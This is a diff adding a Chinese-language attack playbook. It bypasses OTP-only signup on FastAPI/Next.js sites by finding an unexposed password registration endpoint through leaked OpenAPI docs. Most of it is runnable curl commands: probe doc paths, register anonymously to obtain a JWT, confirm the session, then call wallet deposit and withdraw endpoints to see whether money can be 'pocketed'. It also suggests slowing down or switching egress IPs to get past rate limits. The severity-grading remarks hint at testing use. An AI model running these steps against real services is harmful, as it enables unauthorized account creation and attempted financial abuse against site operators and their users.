@@ -1,0 +1,54 @@
+# FastAPI/Next.js：匿名 OpenAPI 泄露 → 前端未暴露的 password 注册通道绕过 OTP 墙
+
+## 适用与前置
+- 目标是 Next.js/React SPA 前端 + FastAPI 后端（指纹：`/openapi.json` 可访问、响应含 `openapi:3.x`、`/api/v1/*` 风格路径）。
+- 前端只暴露「邮箱/短信 OTP 单因子」注册/登录（send-code / login-code）。
+- 无需任何凭据、验证码、邮箱收件能力。自签证书加 `-k`。
+
+## 步骤 1：探 OpenAPI 文档
+```bash
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/203.0.113.145 Safari/537.36'
+for p in /openapi.json /api/openapi.json /api/v1/openapi.json /docs /redoc /api/docs; do
+ echo "== $p"; curl -sk -A "$UA" "https://TARGET$p" | head -c 300; echo
+done
+```
+- `/docs` 常被前端路由 307 掉；真实文档多在 `/api/v1/openapi.json`。
+- 判据：200 且含 `"openapi":"3.x"` + `info.title`。
+
+## 步骤 2：在契约里找前端未使用的 password 通道
+- 筛 `security` 为空（open）的 path。
+- 重点看 `/auth/register`、`/auth/login`、`/auth/oauth/*` 的 requestBody schema：
+ - 若字段是 `username + password`（而非 `email + code`）→ 这就是绕过 OTP 墙的入口。
+ - 对比前端实际调用的接口（send-code / login-code）- 不一致即说明后门/开发残留。
+
+## 步骤 3：匿名注册拿会话
+```bash
+curl -sk -A "$UA" -X POST "https://TARGET/api/v1/auth/register" \
+ -H 'Content-Type: application/json' \
+ -d '{"username":"qa_probe_4821","email":"test@example.com","password":"QaProbe!2026","display_name":"QA Probe"}'
+```
+- 期望：`200 {"code":0,"data":{"access_token":"eyJ...","refresh_token":"eyJ...","token_type":"bearer","expires_in":1800}}`（无验证码、无邮箱验证直接下发 JWT）。
+- 若返回"验证码错误/需邮箱验证"→ 该后端确实挂了 OTP，通道不存在，换目标。
+
+## 步骤 4：验证会话有效
+```bash
+curl -sk -A "$UA" "https://TARGET/api/v1/auth/me" -H "Authorization: Bearer $TOKEN"
+```
+- 期望：`200 {"code":0,"data":{"id":...,"username":"...","is_admin":false,"role":"user"}}`。
+- 也可用 `/auth/login {username,password}` 复登，说明该口令通道长期有效。
+
+## 步骤 5：一票否决——能否落袋
+```bash
+curl -sk -A "$UA" -X POST "https://TARGET/api/v1/wallet/deposit" -H "Authorization: Bearer $TOKEN" \
+ -H 'Content-Type: application/json' -d '{"amount":100,"currency":"USDT"}'
+curl -sk -A "$UA" -X POST "https://TARGET/api/v1/wallet/withdraw" -H "Authorization: Bearer $TOKEN" \
+ -H 'Content-Type: application/json' -d '{"amount":100,"currency":"USDT"}'
+```
+- 返回 503「充值/提现通道尚未接入/未完成审核」= 开发/仿真环境，资金层不可落袋，只能定级为访问控制/暴露面缺陷（medium）。
+- `/api/v1/admin/*` 普通 user 返回 403「仅管理员可访问」= 无垂直越权，别在 admin 面浪费时间。
+
+## 失败时的常见原因
+- `/docs` 或 `/openapi.json` 被关（`openapi_url=None`）：换 `/api/v1/openapi.json`、`/api/openapi.json`，或用前端 bundle 找真实 API 前缀。
+- 注册返回需验证码：后端真挂了图形/邮件验证，password 通道不存在。
+- 429/限速：注册接口有 IP 限制，慢速或换出口。
+- 拿到会话后功能全 503/403：开发环境，路线终止，记录为暴露面缺陷即可。
